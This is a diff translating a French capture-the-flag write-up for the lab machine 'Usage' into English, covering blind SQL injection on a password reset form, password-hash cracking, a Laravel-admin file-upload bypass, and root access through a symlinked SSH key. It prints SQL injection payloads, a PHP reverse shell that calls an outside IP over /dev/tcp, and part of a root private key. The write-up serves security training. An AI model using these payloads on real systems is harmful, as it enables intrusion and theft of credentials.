@@ -38,21 +38,21 @@ Skills:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (1134).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (1135).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -vvv -Pn --min-rate 5000 10.10.11.18 -oG allPorts
@@ -60,15 +60,15 @@ nmap -p- --open -sS -n -vvv -Pn --min-rate 5000 10.10.11.18 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{D21E61C5-F575-4833-8519-56ADE5732D9A}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (21,22,80)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (21,22,80)
 
 <figure><img src="../../../.gitbook/assets/{AF5F5CA2-EFBC-4F7E-A43F-98F59F4A2246}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port version scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80 10.10.11.18 -oN targeted
@@ -76,25 +76,25 @@ nmap -sCV -p22,80 10.10.11.18 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/{0205AB49-C643-4D67-99F8-4935FDF6BA35}.png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP:
+To resolve domain names into IP addresses via DNS, we insert the domain name associated with its IP address into the `/etc/hosts` file:
 
 ### Port 80:
 
-Sur le port 80, nous allons créer un compte utilisateur avec un e-mail fictif "`test@test.com`" dans la section d'inscription.
+On port 80, we will create a user account with a fictitious email "`test@test.com`" in the registration section.
 
 <figure><img src="../../../.gitbook/assets/{B0B7A0B7-F05B-4487-A90F-D1E9B6E553CA}.png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability [SQLI](../../../web/sql-injection/):
 
-Nous découvrons un panneau de réinitialisation de mot de passe vulnérable à une injection SQL
+We discover a password reset panel vulnerable to SQL injection
 
 <figure><img src="../../../.gitbook/assets/{26044F45-FC1F-48DD-8002-77C0FB269074}.png" alt=""><figcaption></figcaption></figure>
 
-. En interceptant les requêtes avec BurpSuite, nous obtenons le message "_We have e-mailed your password_".
+. By intercepting requests with Burp Suite, we get the message "_We have e-mailed your password_".
 
 <figure><img src="../../../.gitbook/assets/image (1136).png" alt=""><figcaption></figcaption></figure>
 
-Lorsque nous tentons une injection SQL basique, cela réussit et nous recevons à nouveau le même message d'erreur, confirmant que l'injection fonctionne. Le test d'injection basique est:
+When we attempt a basic SQL injection, it succeeds and we receive the same error message again, confirming that the injection is working. The basic injection test is:
 
 `iojfeifif' or 1=1-- -`
 
@@ -102,22 +102,22 @@ Lorsque nous tentons une injection SQL basique, cela réussit et nous recevons �
 
 ### Sqli Conditional responses:
 
-> Bien que les résultats de la requête SQL ne soient pas renvoyés et qu'aucun message d'erreur n'apparaisse, l'application affiche le message "We have e-mailed your password" sur la page si la requête renvoie des lignes.
+> Although the SQL query results are not returned and no error messages appear, the application displays the message "We have e-mailed your password" on the page if the query returns any rows.
 
-Nous vérifions cette hypothèse en lançant une injection conditionnelle en utilisant la fonction `substring` pour extraire les premières lettres du nom de la base de données.
+We check this assumption by running a conditional injection using the `substring` function to extract the first letters of the database name.
 
 Exemples d'injection :
 
-* Tester la première lettre du nom de la base :\
+* Test the first letter of the database name:\
   `dwwdw' or substring(database(),1,1)='u'-- -`
-* Tester la deuxième lettre du nom de la base :\
+* Test the second letter of the database name:\
   `dwwdw' or substring(database(),2,1)='s'-- -`
 
 <figure><img src="../../../.gitbook/assets/image (1137).png" alt=""><figcaption></figcaption></figure>
 
-### Énumeration nom de la base de données:
+### Database name enumeration:
 
-Nous automatisons le processus de découverte du nom de la base de données en utilisant un script Python qui envoie des requêtes avec des charges utiles spécifiques et récupère les résultats lorsque le serveur affiche la réponse "We have e-mailed your password".
+We automate the database name discovery process using a Python script that sends queries with specific payloads and retrieves the results when the server displays the response "We have e-mailed your password".
 
 ```python
 #!/usr/bin/python3
@@ -186,9 +186,9 @@ if __name__ == '__main__':
 
 <figure><img src="../../../.gitbook/assets/image (1138).png" alt="" width="440"><figcaption></figcaption></figure>
 
-### Énumération des bases de données :
+### Database enumeration:
 
-Nous modifions la charge utile pour énumérer toutes les bases de données présentes sur le serveur. Nous utilisons la fonction `group_concat` de la base de données `information_schema.schemata` pour récupérer toutes les bases de données disponibles. Cette étape permet de découvrir toutes les bases de données présentes.
+We modify the payload to list all databases present on the server. We use the `group_concat` function of the `information_schema.schemata` database to retrieve all available databases. This step allows you to discover all the databases present.
 
 {% code overflow="wrap" fullWidth="false" %}
 ```sql
@@ -264,9 +264,9 @@ if __name__ == '__main__':
 
 <figure><img src="../../../.gitbook/assets/{0924BE89-8289-43C8-B1E6-365D9CEB6985}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-### Énumération des tables de la base `usage_blog` :
+### List of tables in the `usage_blog` database:
 
-Après avoir trouvé la base de données `usage_blog`, nous modifions à nouveau la charge utile pour énumérer les tables de cette base de données. Nous utilisons la fonction `group_concat` pour récupérer les noms de toutes les tables de la base `usage_blog`.
+After finding the `usage_blog` database, we modify the payload again to enumerate the tables in that database. We use the `group_concat` function to retrieve the names of all the tables in the `usage_blog` database.
 
 {% code overflow="wrap" %}
 ```sql
@@ -342,9 +342,9 @@ if __name__ == '__main__':
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1139).png" alt=""><figcaption></figcaption></figure></div>
 
-### Énumération des colonnes de la table `admin_users` :
+### Enumeration of the columns of the `admin_users` table:
 
-Une fois les tables identifiées, nous ciblons la table `admin_users` pour énumérer ses colonnes. Nous utilisons encore une fois la fonction `group_concat` pour récupérer les noms des colonnes de cette table spécifique.
+Once the tables are identified, we target the `admin_users` table to enumerate its columns. We use the `group_concat` function again to retrieve the column names of this specific table.
 
 {% code overflow="wrap" %}
 ```sql
@@ -423,7 +423,7 @@ if __name__ == '__main__':
 
 ### Affichage des `username` et `password` :
 
-Pour afficher les identifiants et mots de passe des utilisateurs dans la table `admin_users`, la requête SQL sera modifiée de manière à concaténer les champs `username` et `password`
+To display user IDs and passwords in the `admin_users` table, the SQL query will be modified to concatenate the `username` and `password` fields
 
 {% code overflow="wrap" %}
 ```sql
@@ -501,9 +501,9 @@ if __name__ == '__main__':
 
 <figure><img src="../../../.gitbook/assets/{8CE976F0-7703-4875-8A74-A1BDB5EB3AEF}.png" alt=""><figcaption></figcaption></figure>
 
-### Crackage du mot de passe avec John :
+### Password cracking with John:
 
-Une fois le hash du mot de passe récupéré, vous pouvez utiliser **John** pour le cracker avec un dictionnaire comme **rockyou.txt** :
+Once the password hash is recovered, you can use **John** to crack it with a dictionary like **rockyou.txt**:
 
 ```bash
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
@@ -517,27 +517,27 @@ john --wordlist=/usr/share/wordlists/rockyou.txt hash
 
 <figure><img src="../../../.gitbook/assets/{3EE46AEE-53ED-4C4E-8C0B-2B9B26762027}.png" alt=""><figcaption></figcaption></figure>
 
-Une fois les identifiants trouvés, il est possible de se connecter au panel administrateur en modifiant le fichier `/etc/hosts` pour ajouter l'entrée `admin.usage.htb`.
+Once the credentials have been found, it is possible to connect to the administrator panel by modifying the `/etc/hosts` file to add the `admin.usage.htb` entry.
 
 <figure><img src="../../../.gitbook/assets/{89C865F0-B2DF-4986-B392-D99CEAB9DF7A}.png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability File Upload (Laravel-admin)
 
-Dans l'application Laravel-admin, une section permet de télécharger un avatar. En exploitant cette fonctionnalité, nous pouvons envoyer un fichier malveillant pour obtenir un accès non autorisé au serveur.
+In the Laravel-admin application, a section allows you to upload an avatar. By exploiting this feature, we can send a malicious file to gain unauthorized access to the server.
 
 {% embed url="https://flyd.uk/post/cve-2023-24249/" %}
 
 <figure><img src="../../../.gitbook/assets/image (1110).png" alt=""><figcaption></figcaption></figure>
 
-### **Étapes d'exploitation :**
+### **Operation steps:**
 
-1. **Interception et modification du fichier d'avatar** :
-   * Interceptez la requête avec Burp Suite.
-   * Modifiez la valeur de la variable `filename` pour y ajouter l'extension PHP après un faux fichier d'image, par exemple : `hack.jpg.php`.
+1. **Interception and modification of the avatar file**:
+   * Intercept the request with Burp Suite.
+   * Change the value of the `filename` variable to add the PHP extension after a fake image file, for example: `hack.jpg.php`.
 
 <figure><img src="../../../.gitbook/assets/image (1115).png" alt=""><figcaption></figcaption></figure>
 
-* Le contenu du fichier doit être un reverse shell, tel que :
+* The contents of the file must be a reverse shell, such as:
 
 ```php
 <?php system("bash -c 'bash -i >& /dev/tcp/10.10.14.9/443 0>&1'"); ?>
@@ -545,9 +545,9 @@ Dans l'application Laravel-admin, une section permet de télécharger un avatar.
 
 <figure><img src="../../../.gitbook/assets/image (1114).png" alt=""><figcaption></figcaption></figure>
 
-**Mise en écoute avec Netcat** :
+**Listening with Netcat**:
 
-* Lancez l'écoute sur le port 443 avec Netcat :
+* Start listening on port 443 with Netcat:
 
 ```bash
 nc -nlvp 443 
@@ -555,7 +555,7 @@ nc -nlvp 443
 
 <figure><img src="../../../.gitbook/assets/image (1116).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Exécutez les commandes suivantes pour rendre la session shell plus interactive :
+Run the following commands to make the shell session more interactive:
 
 ```bash
 script /dev/null -c bash
@@ -576,7 +576,7 @@ stty rows 44 columns 184
 
 ### Information leakage
 
-Dans le répertoire de l’utilisateur `dash`, un fichier `.monitrc` est accessible, contenant des informations sensibles
+In the directory of user `dash`, a file `.monitrc` is accessible, containing sensitive information
 
 <figure><img src="../../../.gitbook/assets/image (1118).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -584,13 +584,13 @@ Dans le répertoire de l’utilisateur `dash`, un fichier `.monitrc` est accessi
 
 <figure><img src="../../../.gitbook/assets/image (1119).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Ce mot de passe correspond à l’utilisateur `XANDER`.
+This password corresponds to the user `XANDER`.
 
 <figure><img src="../../../.gitbook/assets/image (1120).png" alt="" width="563"><figcaption></figcaption></figure>
 
 ### Abusing Sudoers Binary:
 
-En exécutant la commande `sudo -l` en tant qu’utilisateur `xander`, on découvre la possibilité d’exécuter le binaire `usage_management` avec trois options :
+By running the `sudo -l` command as user `xander`, we discover the possibility of running the `usage_management` binary with three options:
 
 1. _`Project Backup`_
 2. _`Backup MySQL data`_
@@ -598,7 +598,7 @@ En exécutant la commande `sudo -l` en tant qu’utilisateur `xander`, on décou
 
 <figure><img src="../../../.gitbook/assets/image (1121).png" alt=""><figcaption></figcaption></figure>
 
-En sélectionnant la première option ("Project Backup"), le programme crée un fichier `.zip` avec un backup en tant qu’utilisateur `root`.
+By selecting the first option ("Project Backup"), the program creates a file `.zip` with a backup as user `root`.
 
 <figure><img src="../../../.gitbook/assets/image (1122).png" alt=""><figcaption></figcaption></figure>
 
@@ -608,7 +608,7 @@ En sélectionnant la première option ("Project Backup"), le programme crée un 
 
 {% embed url="https://github.com/NationalSecurityAgency/ghidra" %}
 
-Installez et exécutez GHIDRA pour analyser le binaire :
+Install and run GHIDRA to analyze the binary:
 
 ```bash
 cd /opt
@@ -623,13 +623,13 @@ unzip ghidra_11.2.1_PUBLIC_20241105.zip
 
 <figure><img src="../../../.gitbook/assets/image (1125).png" alt=""><figcaption></figcaption></figure>
 
-* Dans la fonction de `Project Backup`, on observe que cette fonctionnalité compresse le contenu de `/var/www/html` dans un fichier `project.zip` avec les droits root.
+* In the `Project Backup` function, we observe that this functionality compresses the content of `/var/www/html` into a `project.zip` file with root rights.
 
 <figure><img src="../../../.gitbook/assets/image (1126).png" alt=""><figcaption></figcaption></figure>
 
 {% embed url="https://book.hacktricks.xyz/linux-hardening/privilege-escalation/wildcards-spare-tricks?source=post_page-----16397895490f--------------------------------" %}
 
-**Création d’un lien symbolique pour accéder à la clé SSH root** : Pour exploiter cette fonctionnalité, créez un lien symbolique vers la clé SSH root dans le répertoire `html`
+**Creating a symbolic link to access the root SSH key**: To exploit this functionality, create a symbolic link to the root SSH key in the `html` directory
 
 ```bash
 cd /var/www/html
@@ -639,13 +639,13 @@ ln -s /root/.ssh/id_rsa id_rsa
 
 <figure><img src="../../../.gitbook/assets/image (1127).png" alt=""><figcaption></figcaption></figure>
 
-**Exécution du script en tant qu’utilisateur root** :
+**Running the script as root**:
 
 * Lancez le script `usage_management` :
 
 <figure><img src="../../../.gitbook/assets/image (1128).png" alt=""><figcaption></figcaption></figure>
 
-* Dans le fichier `project.zip`, récupérez la clé privée root (`id_rsa`).
+* In the `project.zip` file, get the root private key (`id_rsa`).
 
 <figure><img src="../../../.gitbook/assets/image (1130).png" alt=""><figcaption></figcaption></figure>
 
@@ -659,9 +659,9 @@ H2sfTWZeFDLGmqMhrqDdAAAACnJvb3RAdXNhZ2UBAgM=
 -----END OPENSSH PRIVATE KEY-----
 ```
 
-**Connexion SSH avec la clé root** :
+**SSH connection with root key**:
 
-* Utilisez la clé pour vous connecter en tant que root :
+* Use the key to log in as root:
 
 ```bash
 ssh -i id_rsa root@10.10.11.18
